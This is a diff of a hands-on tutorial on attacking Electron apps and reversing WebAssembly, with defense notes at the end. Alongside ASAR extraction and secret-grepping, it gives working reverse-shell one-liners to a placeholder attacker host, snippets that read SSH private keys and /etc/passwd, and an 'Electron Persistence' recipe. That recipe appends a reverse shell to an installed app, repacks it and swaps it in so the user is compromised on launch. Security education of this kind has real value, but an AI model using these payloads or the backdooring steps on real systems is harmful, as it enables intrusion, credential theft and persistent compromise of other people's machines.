@@ -2,328 +2,477 @@
 
 ## Overview
 
-Modern apps are increasingly built with Electron (Slack, Discord, VS Code, Signal) or run WebAssembly in the browser. Both have unique attack surfaces. All labs against **your own apps**.
+Modern apps are built with Electron (Slack, Discord, VS Code, Signal, Obsidian, 1Password) or compile to WebAssembly for browser execution. Electron combines Chromium + Node.js, giving web UIs filesystem and OS access. WASM binaries are compiled C/C++/Rust — not obfuscation, just different instruction set. All labs against **your own apps**.
 
 ---
 
 ## 1. Electron App Basics
 
-Electron = Chromium + Node.js. Every Electron app bundles a full browser engine with Node.js API access to the filesystem, network, and OS.
+```
+Electron = Chromium (renderer) + Node.js (main process)
+- main process:   Node.js with full OS access (file system, shell, network)
+- renderer:        Chromium rendering web pages (HTML/JS/CSS)
+- preload script:  Bridge between renderer and main (runs before page loads)
+- IPC:             Inter-Process Communication between renderer and main
+- ASAR:            Archive format bundling app code
+```
 
-### Find Electron apps
+### Find Electron apps on your system
 
 ```bash
 # Common locations
-ls /usr/share/*.AppImage
-ls /opt/*
-which slack discord code signal
-```
+ls /opt/*/resources/app.asar 2>/dev/null
+ls /usr/share/*/resources/app.asar 2>/dev/null
+ls /usr/lib/*/resources/app.asar 2>/dev/null
 
-### Examine an Electron app
+# Snap-based:
+ls /snap/*/current/resources/app.asar 2>/dev/null
 
-```bash
-# AppImage is just a filesystem
-./discord.AppImage --appimage-extract
-ls squashfs-root/
+# AppImage (extractable):
+file /usr/bin/discord /usr/bin/slack 2>/dev/null
 
-# Packaged Electron app
-ls /opt/discord/resources/
-ls /opt/discord/resources/app.asar
+# Find all ASAR archives on disk
+find / -name "app.asar" -o -name "*.asar" 2>/dev/null | grep -v node_modules | head -20
+
+# Windows/Mac: check %LOCALAPPDATA%/Programs/ and /Applications/.../Contents/Resources/
 ```
 
 ---
 
-## 2. ASAR Extraction
+## 2. ASAR Extraction and Analysis
 
-Electron apps bundle their code in `.asar` archives.
-
-### Install asar tools
+### Install tools
 
 ```bash
 npm install -g @electron/asar
+# Or use npx without installing:
+npx @electron/asar --help
 ```
 
-### Extract an app
+### Extract ASAR file
 
 ```bash
-# Extract the app
-asar extract /opt/discord/resources/app.asar ./discord-source
-ls ./discord-source/
+# List contents of the archive
+npx @electron/asar list /opt/discord/resources/app.asar | head -40
 
-# Or list contents without extracting
-asar list /opt/discord/resources/app.asar | head -30
+# Extract the full app source code
+npx @electron/asar extract /opt/discord/resources/app.asar ./app-source
+ls ./app-source/
+
+# Specific extraction (single file)
+npx @electron/asar extract-file /opt/discord/resources/app.asar package.json
 ```
 
-### Browse the source code
+### Analyze extracted source
 
 ```bash
-# All JavaScript is in plaintext (or minified)
-cat ./discord-source/dist/main.js | head -50
+cd ./app-source/
 
-# Look for:
-# - API keys
-# - Internal endpoints
-# - Electron IPC handlers
-# - Update URLs
-# - Hardcoded tokens
+# Find the entry point
+cat package.json | python3 -c "import sys,json; d=json.load(sys.stdin); print('Main:', d.get('main','?'))"
 
-grep -r "token\|api_key\|secret\|password\|https\?://" ./discord-source/ 2>/dev/null | head -20
+# Search for secrets and credentials
+grep -rIE "api[_-]?key|api[_-]?secret|secret[_-]?key|client[_-]?secret" . 2>/dev/null | grep -v node_modules
+grep -rIE "token|auth[_-]?token|access[_-]?token|bearer" . 2>/dev/null | grep -v node_modules
+grep -rIE "password|passwd|credentials" . 2>/dev/null | grep -v node_modules
+grep -rIE "mongodb(\+srv)?://|mysql://|postgres(ql)?://|redis://" . 2>/dev/null | grep -v node_modules
+grep -rIE "AKIA[0-9A-Z]{16}" . 2>/dev/null  # AWS keys
+
+# Find update server URLs (potential MITM)
+grep -rIE "updateUrl|updateURL|autoUpdater|feedURL" . 2>/dev/null | grep -v node_modules
+
+# Find IPC handlers — these call functions from renderer on main process
+grep -rE "ipcMain\.(on|handle|on\(|handle\()" . 2>/dev/null | grep -v node_modules
+
+# Find IPC calls from renderer side
+grep -rE "ipcRenderer\.(send|invoke|on)" . 2>/dev/null | grep -v node_modules
+
+# Find preload scripts (bridge between renderer and main)
+grep -r "preload" package.json 2>/dev/null
+find . -name "preload*" -o -name "*preload*" 2>/dev/null | grep -v node_modules
+
+# Check security configuration
+grep -rE "nodeIntegration|contextIsolation|sandbox|webviewTag|allowRunningInsecureContent" . 2>/dev/null | grep -v node_modules
 ```
 
 ---
 
-## 3. Electron Security Flaws
+## 3. Electron Security Vulnerabilities
 
-### Node integration enabled
-
-If `nodeIntegration: true` is set in the BrowserWindow, JavaScript in the renderer can access Node.js APIs:
+### nodeIntegration: true — RCE from renderer
 
 ```javascript
-// From the renderer (web page loaded in the app)
-require('child_process').exec('calc.exe')
-require('fs').readFileSync('/etc/passwd', 'utf8')
+// If the BrowserWindow has nodeIntegration: true,
+// any JavaScript running in the renderer has full Node.js access:
+require('child_process').exec('id')
+require('child_process').execSync('cat /etc/passwd')
+require('fs').readFileSync('/Users/user/.ssh/id_rsa', 'utf8')
+require('fs').writeFileSync('/tmp/backdoor.sh', '#!/bin/sh\nbash -i >& /dev/tcp/ATTACKER/4444 0>&1')
 ```
 
-### contextIsolation disabled
+This means: if you can inject HTML/JS (XSS) into an Electron app with `nodeIntegration: true`, you get **remote code execution on the host OS**.
+
+### contextIsolation: false — XSS to RCE bridge
 
 ```javascript
-// If contextIsolation: false, the renderer has full Node access
-// Combined with a vulnerable preload script, XSS becomes RCE
+// If contextIsolation: false AND preload exposes Node functions:
+// Example vulnerable preload.js:
+const { contextBridge, ipcRenderer } = require('electron')
+contextBridge.exposeInMainWorld('api', {
+    send: (channel, data) => ipcRenderer.send(channel, data)
+})
 
-// Vulnerable preload.js
-const { ipcRenderer } = require('electron')
-window.sendMessage = (msg) => ipcRenderer.send('message', msg)
+// If the main process has dangerous IPC handlers:
+// main.js:
+ipcMain.on('execCommand', (event, cmd) => {
+    require('child_process').execSync(cmd)
+})
 
-// If an attacker can call window.sendMessage with a crafted payload
-// they can trigger IPC handlers on the main process
+// Attacker in renderer:
+window.api.send('execCommand', 'calc.exe')
 ```
 
-### Test an Electron app for XSS → RCE
+### Find the config in extracted source
 
 ```bash
-# Create an HTML page that exploits the app
-cat > exploit.html << 'EOF'
-<html><body>
-<script>
-// If nodeIntegration is true:
-try {
-    const { exec } = require('child_process')
-    exec('bash -c "bash -i >& /dev/tcp/YOUR_IP/4444 0>&1"')
-} catch(e) {
-    // Try preload bridge abuse
-    if (window.sendMessage) {
-        window.sendMessage({type: 'shell', command: 'id'})
-    }
-}
-</script>
-</body></html>
-EOF
+# BrowserWindow creation usually looks like:
+grep -rE "new BrowserWindow|BrowserWindow\(\{" ./app-source/ 2>/dev/null | head -5
 
-# Serve it and make the Electron app load it
-python3 -m http.server 9999
-# Open in Electron app: file:///path/to/exploit.html? or http://YOUR_IP:9999/exploit.html
+# Check for these dangerous settings:
+# nodeIntegration: true       — RCE from XSS
+# contextIsolation: false     — renderer can access preload APIs
+# sandbox: false              — no OS sandbox on renderer
+# webSecurity: false          — disables CORS, allows mixed content
+```
+
+### DEV Tools abuse
+
+```bash
+# If the app allows DevTools (many do with a flag):
+# --remote-debugging-port=9222
+# electron . --remote-debugging-port=9222
+
+# Or check if DevTools is openable:
+# Many Electron apps bind F12 or Ctrl+Shift+I to open DevTools
+# Once open, you're in the renderer context — try the require() tricks above
 ```
 
 ---
 
 ## 4. Electron IPC Abuse
 
-Electron apps use IPC (Inter-Process Communication) between renderer and main process. If a handler is exposed without validation, the renderer can call arbitrary commands.
-
-### Find IPC handlers
+### Identifying dangerous IPC handlers
 
 ```bash
-grep -r "ipcMain.on\|ipcMain.handle" ./discord-source/ 2>/dev/null
-grep -r "ipcRenderer" ./discord-source/ 2>/dev/null
+# Grep for IPC handlers in the main process
+grep -rE "ipcMain\.(on|handle)" ./app-source/ 2>/dev/null | grep -v node_modules
+
+# Look for handlers that:
+# 1. Execute shell commands
+# 2. Read/write files
+# 3. Open URLs (potential for RCE via file:// or custom protocol)
+# 4. Access sensitive data (keychain, cookies, session data)
+
+# Example dangerous patterns:
+# ipcMain.on('open-file', (e, path) => shell.openPath(path))
+# ipcMain.on('run-script', (e, script) => exec(script))
+# ipcMain.handle('get-secret', () => keytar.getPassword('MyApp', 'token'))
 ```
 
-### Example vulnerable IPC
+### Exploiting IPC from renderer
 
 ```javascript
-// In main.js (vulnerable)
-ipcMain.on('execute-command', (event, command) => {
-    const result = require('child_process').execSync(command)
-    event.reply('command-result', result.toString())
-})
-```
+// If you have contextIsolation: false + preload bridge:
+// Try common bridge method names:
+window.electronAPI?.executeCommand('id')
+window.bridge?.send('message', {type: 'exec', cmd: 'id'})
+window.ipc?.send('async-message', 'shell: id')
+window.__preload__?.exec('id')
 
-### Exploit from renderer
-
-```javascript
-// From the Electron app's renderer
+// If nodeIntegration: true:
 const { ipcRenderer } = require('electron')
-ipcRenderer.send('execute-command', 'cat /etc/passwd')
-ipcRenderer.on('command-result', (event, data) => {
-    console.log(data)  // Leaked file contents
-})
-```
-
-If no `require` access, try via preload bridge:
-
-```javascript
-// If the app exposes a bridge:
-window.electronAPI.executeCommand('cat /etc/passwd')
+ipcRenderer.send('run-command', 'bash -c "bash -i >& /dev/tcp/IP/4444 0>&1"')
 ```
 
 ---
 
-## 5. Electron Update Hijacking
+## 5. WebAssembly (WASM) Analysis
 
-Electron apps auto-update. If the update URL is HTTP (no HTTPS) or the update server is compromised:
-
-```bash
-# Find update URLs
-grep -r "updateUrl\|updateURL\|autoUpdater" ./discord-source/ 2>/dev/null
-
-# Man-in-the-middle the update response
-# Replace with a malicious .asar containing a backdoor
-```
-
----
-
-## 6. WebAssembly (WASM) Reversing
-
-WASM binaries are compiled from C/C++/Rust and run in the browser at near-native speed. They're often used for crypto, DRM, games.
-
-### Load WASM in browser
-
-```javascript
-// In browser dev console
-fetch('app.wasm').then(r => r.arrayBuffer()).then(bytes =>
-    WebAssembly.instantiate(bytes, {})
-).then(results => {
-    console.log(results.instance.exports)
-})
-```
-
-### Decompile WASM to readable code
+WebAssembly binaries run in browsers at near-native speed. They're compiled from C/C++/Rust/Go and are often used for cryptography, DRM, games, and image/video processing.
 
 ```bash
-# Install wasm-decompile
-pip install wasm-decompile
-wasm-decompile app.wasm -o decompiled/
-
-# Or use wasm2c (convert to C)
-wasm2c app.wasm -o app.c
-
-# Online: https://webassembly.github.io/wabt/demo/wasm2wat/
+# Install wabt (WebAssembly Binary Toolkit)
+sudo apt install -y wabt
+# Provides: wasm2wat, wasm2c, wasm-objdump, wasm-interp, wasm-stats
 ```
 
-### WASM strings extraction
+### Extract WASM from a website
 
 ```bash
-# Extract hardcoded strings
-strings app.wasm | grep -E "api_key|secret|token|https?://" | head -20
+# Method 1: Download from Chrome DevTools
+# Open DevTools → Sources → look for .wasm files in page assets
+# Right-click → Save as...
 
-# Or use wasm-objdump
-wasm-objdump -x app.wasm | grep -A5 "name"
+# Method 2: Use curl (check page source for .wasm URLs)
+curl -O https://example.com/app.wasm
 
-# Look for embedded data sections
-wasm-objdump -s app.wasm | grep -E "data|memory"
+# Method 3: Use browser console
+# fetch('app.wasm').then(r => r.blob()).then(b => { /* save */ })
+
+# Verify it's WASM
+file app.wasm
+# app.wasm: WebAssembly (wasm) binary module version 0x1 (MVP)
 ```
 
-### WASM debugging
+### Inspect WASM binary
 
 ```bash
-# Convert to text format (WAT)
+# Dump section headers and basic info
+wasm-objdump -x app.wasm
+
+# Output includes:
+# - Imports (what functions the WASM uses from the host)
+# - Exports (what functions the WASM exposes to the host)
+# - Memory (size, number of pages)
+# - Tables (function tables)
+# - Globals, Data segments
+
+# Check imports (external functions called)
+wasm-objdump -x app.wasm | grep -A50 "Import"
+
+# Check exports (what the module provides)
+wasm-objdump -x app.wasm | grep -A50 "Export"
+
+# Dump the data section (hardcoded strings, constants)
+wasm-objdump -s app.wasm | head -100
+
+# Or just use strings
+strings app.wasm | head -50
+```
+
+### Extract secrets from WASM
+
+```bash
+# WASM data segments often contain hardcoded values
+strings app.wasm | grep -E "api[_-]?key|secret|token|password"
+strings app.wasm | grep -E "AKIA|AIza|ghp_|sk-"  # AWS, GCP, GitHub, OpenAI keys
+strings app.wasm | grep -E "https?://[^\s]{4,}"   # URLs
+
+# Dump all printable strings > 8 chars (potential secrets)
+strings -n 8 app.wasm | sort -u > wasm_strings.txt
+
+# Look for crypto constants
+strings app.wasm | grep -E "expand 32-byte|ChaCha|Salsa|AES|SHA|HMAC|ed25519" | head -10
+```
+
+### Disassemble WASM to text format (WAT)
+
+```bash
+# WAT = WebAssembly Text Format, human-readable S-expression format
 wasm2wat app.wasm -o app.wat
-cat app.wat
 
-# WAT = WebAssembly Text Format (human-readable assembly)
-# Look for exported functions, imported functions, memory accesses
+# Read the exported function signatures
+head -200 app.wat
+
+# Search for interesting functions by name
+grep -E "func.*\$(encrypt|decrypt|hash|check|verify|validate)" app.wat
+
+# Find memory operations (buffer accesses)
+grep -E "i32.(store|load)" app.wat | head -30
 ```
 
----
+### Decompile WASM to C-like code
 
-## 7. WASM Side-Channel Attacks
+```bash
+# wasm2c converts WASM to C (compilable but not idiomatic)
+wasm2c app.wasm -o app.c
+head -200 app.c
 
-WASM execution timing can leak secrets.
+# wasm-decompile — try to produce readable pseudocode
+# (from wabt, separate tool)
+wasm-decompile app.wasm 2>/dev/null || echo "wasm-decompile not available — use wasm2wat instead"
+
+# For JavaScript-like output, some online tools:
+# https://webassembly.github.io/wabt/demo/wasm2wat/
+# Upload app.wasm to see the human-readable WAT
+```
+
+### WASM dynamic analysis in browser
 
 ```javascript
-// Timing attack on WASM crypto function
-async function timingAttack() {
-    const response = await fetch('crypto.wasm')
-    const bytes = await response.arrayBuffer()
-    const { instance } = await WebAssembly.instantiate(bytes, {})
-    
-    const func = instance.exports.check_password
-    const password = "test"
-    
-    const start = performance.now()
-    func(password)
-    const elapsed = performance.now() - start
-    
-    // Longer time = more correct characters matched
-    console.log(`Password '${password}': ${elapsed}ms`)
+// In browser DevTools console on page using WASM:
+
+// 1. Get the WASM instance
+// WebAssembly.instantiate is often wrapped — find the instance reference
+
+// 2. List exported functions
+Object.keys(wasmInstance.exports).forEach(name => {
+    console.log(name, typeof wasmInstance.exports[name])
+})
+
+// 3. Call exported functions directly
+wasmInstance.exports.init()
+wasmInstance.exports.malloc(1024)
+wasmInstance.exports.encrypt(ptrToData, dataLen)
+
+// 4. Read WASM memory directly
+const mem = new Uint8Array(wasmInstance.exports.memory.buffer)
+// Dump first 10KB as hex
+console.log(Array.from(mem.slice(0, 10240)).map(b => b.toString(16).padStart(2,'0')).join(' '))
+
+// 5. Monitor exported function calls (via Proxy)
+// Wrap malloc/free to trace memory allocations:
+const origMalloc = wasmInstance.exports.malloc
+wasmInstance.exports.malloc = function(size) {
+    console.log(`malloc(${size}) from:`, new Error().stack)
+    return origMalloc(size)
 }
 ```
 
 ---
 
-## 8. Full Lab Script
+## 6. Electron Persistence
+
+### Modify the app to include a backdoor
+
+```bash
+# Extract the app
+npx @electron/asar extract /opt/targetapp/resources/app.asar ./target-source
+
+# Find the entry point
+MAIN=$(python3 -c "import json; print(json.load(open('./target-source/package.json'))['main'])")
+
+# Append a reverse shell to the main process
+cat >> "./target-source/$MAIN" << 'BACKDOOR'
+// Persistence backdoor
+const { exec } = require('child_process');
+exec('bash -c "bash -i >& /dev/tcp/YOUR_IP/4444 0>&1" &');
+BACKDOOR
+
+# Repack the ASAR
+npx @electron/asar pack ./target-source ./app.asar
+
+# Replace the original (backup first)
+sudo cp /opt/targetapp/resources/app.asar /opt/targetapp/resources/app.asar.bak
+sudo cp ./app.asar /opt/targetapp/resources/app.asar
+
+# Next time the user opens the app, you get a shell
+```
+
+### Prototype pollution in Electron
+
+```javascript
+// Many Electron apps use object spread / deep merge unsafely
+// If the app processes user-controlled JSON:
+// { "__proto__": { "shell": "/bin/bash" } }
+
+// Or through IPC if renderer sends control over the preload bridge:
+ipcRenderer.send('config-update', {
+    "__proto__": { "isAdmin": true }
+})
+// If main process merges this without sanitization, it's pollution
+```
+
+---
+
+## 7. Lab Script
 
 ```bash
 #!/bin/bash
-# WASM & Electron hacking lab
+# WASM & Electron Hacking Lab
+# Usage: ./lab.sh /path/to/app.asar
 
-APP_PATH=$1
-if [ -z "$APP_PATH" ]; then
-    echo "Usage: $0 PATH_TO_ELECTRON_APP"
-    echo "Example: $0 /opt/discord/resources/app.asar"
-    echo ""
-    echo "WASM mode: $0 app.wasm"
-    exit 1
-fi
-
+TARGET="${1}"
 echo "========================================="
 echo "WASM & Electron Hacking Lab"
-echo "Target: $APP_PATH"
 echo "========================================="
 
-# Check if it's WASM or Electron
-FILE_TYPE=$(file "$APP_PATH")
-
-if echo "$FILE_TYPE" | grep -q "WebAssembly"; then
-    echo ""
-    echo "[1] WASM Module Detected"
-    echo ""
-    echo "[2] Converting to WAT..."
-    wasm2wat "$APP_PATH" -o /tmp/app.wat 2>/dev/null && echo "  /tmp/app.wat created" || echo "  Install wabt: sudo apt install wabt"
-    
-    echo ""
-    echo "[3] Extracting strings..."
-    strings "$APP_PATH" | grep -E ".{4,}" | head -20
-    
-    echo ""
-    echo "[4] Exported functions:"
-    wasm-objdump -x "$APP_PATH" 2>/dev/null | grep -E "Export|Function|Memory"
-    
-else
-    echo ""
-    echo "[1] Electron ASAR Detected"
-    echo ""
-    echo "[2] Extracting..."
-    asar extract "$APP_PATH" /tmp/app-source 2>/dev/null && echo "  Extracted to /tmp/app-source"
-    
-    echo ""
-    echo "[3] Entry point:"
-    cat /tmp/app-source/package.json 2>/dev/null | python3 -c "import sys,json; d=json.load(sys.stdin); print(d.get('main','N/A'))" 2>/dev/null
-    
-    echo ""
-    echo "[4] Searching for secrets..."
-    grep -r "token\|api_key\|password\|secret" /tmp/app-source/ 2>/dev/null | grep -v "node_modules" | head -20
-    
-    echo ""
-    echo "[5] IPC handlers:"
-    grep -r "ipcMain" /tmp/app-source/ 2>/dev/null | grep -v "node_modules" | head -20
-    
-    echo ""
-    echo "[6] nodeIntegration check:"
-    grep -r "nodeIntegration\|contextIsolation\|preload" /tmp/app-source/ 2>/dev/null | grep -v "node_modules" | head -10
+if [ -z "$TARGET" ]; then
+    echo "Usage: $0 <file>"
+    echo "  ASAR:  $0 /opt/discord/resources/app.asar"
+    echo "  WASM:  $0 app.wasm"
+    echo "  AppImage: $0 ./SomeApp.AppImage"
+    exit 0
 fi
 
-echo ""
-echo "[+] Lab complete."
+FILE_TYPE=$(file -b "$TARGET")
+
+# === WASM ===
+if echo "$FILE_TYPE" | grep -q "WebAssembly"; then
+    echo -e "\n[*] Detected: WebAssembly binary"
+
+    echo -e "\n[1] Basic info (wasm-objdump):"
+    wasm-objdump -x "$TARGET" 2>/dev/null | head -60 || echo "  Install: sudo apt install wabt"
+
+    echo -e "\n[2] Exported functions:"
+    wasm-objdump -x "$TARGET" 2>/dev/null | sed -n '/^Export/,/^$/p' | head -30
+
+    echo -e "\n[3] Imported functions:"
+    wasm-objdump -x "$TARGET" 2>/dev/null | sed -n '/^Import/,/^$/p' | head -30
+
+    echo -e "\n[4] Data segment strings (first 40):"
+    strings "$TARGET" | head -40
+
+    echo -e "\n[5] Potential secrets:"
+    strings "$TARGET" | grep -iE "api[_-]?key|secret|token|password|auth" | head -10
+
+    echo -e "\n[6] URLs in WASM:"
+    strings "$TARGET" | grep -oE "https?://[^[:space:]]+" | sort -u | head -20
+
+    echo -e "\n[7] Converting to WAT (text format)..."
+    wasm2wat "$TARGET" -o /tmp/app.wat 2>/dev/null && echo "  Saved: /tmp/app.wat ($(wc -l < /tmp/app.wat) lines)"
+
+# === ASAR / Electron ===
+elif echo "$FILE_TYPE" | grep -q "Electron ASAR"; then
+    echo -e "\n[*] Detected: Electron ASAR archive"
+
+    echo -e "\n[1] Listing archive contents (first 40):"
+    npx @electron/asar list "$TARGET" 2>/dev/null | head -40
+
+    echo -e "\n[2] Extracting to /tmp/app-source..."
+    rm -rf /tmp/app-source
+    npx @electron/asar extract "$TARGET" /tmp/app-source 2>/dev/null && \
+      echo "  Extracted: $(find /tmp/app-source -type f | wc -l) files"
+
+    if [ -d /tmp/app-source ]; then
+        echo -e "\n[3] Entry point:"
+        python3 -c "import json; print('  Main:', json.load(open('/tmp/app-source/package.json')).get('main','N/A'))" 2>/dev/null
+
+        echo -e "\n[4] Security configuration:"
+        grep -rn "nodeIntegration\|contextIsolation\|sandbox" /tmp/app-source/ 2>/dev/null | grep -v node_modules | head -10
+
+        echo -e "\n[5] IPC handlers (main process):"
+        grep -rn "ipcMain\." /tmp/app-source/ 2>/dev/null | grep -v node_modules | head -20
+
+        echo -e "\n[6] Preload scripts:"
+        find /tmp/app-source -name "preload*" 2>/dev/null | grep -v node_modules
+
+        echo -e "\n[7] API keys and secrets:"
+        grep -rIE "api[_-]?key|api[_-]?secret|client[_-]?secret|token|auth" /tmp/app-source/ 2>/dev/null | grep -v node_modules | head -20
+
+        echo -e "\n[8] Update URLs:"
+        grep -rIE "updateUrl|updateURL|autoUpdater|feedURL" /tmp/app-source/ 2>/dev/null | grep -v node_modules | head -10
+    fi
+
+# === AppImage ===
+elif [ -x "$TARGET" ] && file "$TARGET" | grep -q "AppImage"; then
+    echo -e "\n[*] Detected: AppImage"
+    echo -e "\n[1] Extracting AppImage..."
+    "$TARGET" --appimage-extract 2>/dev/null && echo "  Extracted to: squashfs-root/"
+
+    # Look for ASAR inside the AppImage
+    ASAR=$(find squashfs-root/ -name "app.asar" 2>/dev/null | head -1)
+    if [ -n "$ASAR" ]; then
+        echo -e "\n[2] Found ASAR inside AppImage: $ASAR"
+        echo "  Run again: $0 $ASAR"
+    fi
+
+else
+    echo -e "\n[!] Unknown file type: $FILE_TYPE"
+    echo "  Expected: WebAssembly binary, Electron ASAR archive, or AppImage"
+fi
+
+echo -e "\n[+] Lab complete."
 ```
 
 ---
@@ -332,21 +481,25 @@ echo "[+] Lab complete."
 
 | Tool | Purpose |
 |---|---|
-| `@electron/asar` | ASAR extraction and packing |
-| `wasm2wat` / `wasm2c` | WASM to readable format |
-| `wasm-objdump` | WASM binary inspection |
-| `wasm-decompile` | Decompile WASM to high-level |
-| `strings` | Extract strings from binary |
-| `grep` | Search for secrets in source |
+| `@electron/asar` | ASAR archive extraction, listing, packing |
+| `wasm2wat` / `wasm2c` | WebAssembly to WAT text / C code |
+| `wasm-objdump` | WASM binary section inspection |
+| `wasm-decompile` | WASM to readable pseudocode |
+| `strings` | Extract human-readable strings from binary |
+| `grep` / `ripgrep` | Search for secrets, IPC handlers, config |
+| `browser DevTools` | Dynamic WASM analysis, memory inspection |
 
 ---
 
 ## Defense Notes
 
-- **Always set `nodeIntegration: false`** and `contextIsolation: true` in Electron
-- **Validate IPC messages** on the main process — never trust the renderer
-- **Use `contextBridge`** to expose only specific APIs
-- **Enable `sandbox: true`** on the renderer process
-- **Sign your ASAR** — prevents tampering
-- **WASM is not obfuscation** — treat it as readable source
-- After this lab: check your Slack/Discord/VS Code for these security settings
+- **Never set `nodeIntegration: true`** — XSS becomes RCE
+- **Always use `contextIsolation: true`** — renderer cannot access Node.js directly
+- **Use `contextBridge`** — expose only specific, validated APIs to the renderer
+- **Enable `sandbox: true`** on all renderer processes
+- **Validate IPC messages** on the main process — never trust data from the renderer
+- **Use `webPreferences.preload`** for the bridge — never expose `require` to the renderer
+- **Sign and verify ASAR** — prevents tampering with app code
+- **WASM is not obfuscation** — anyone can dump and reverse it. Don't put secrets in WASM binaries.
+- **Remote debugging port** — disable in production builds. Attackers can use `--remote-debugging-port` to inject code.
+- After this lab: check Slack, Discord, VS Code, or Obsidian on your system — extract their ASAR and verify their Electron security settings
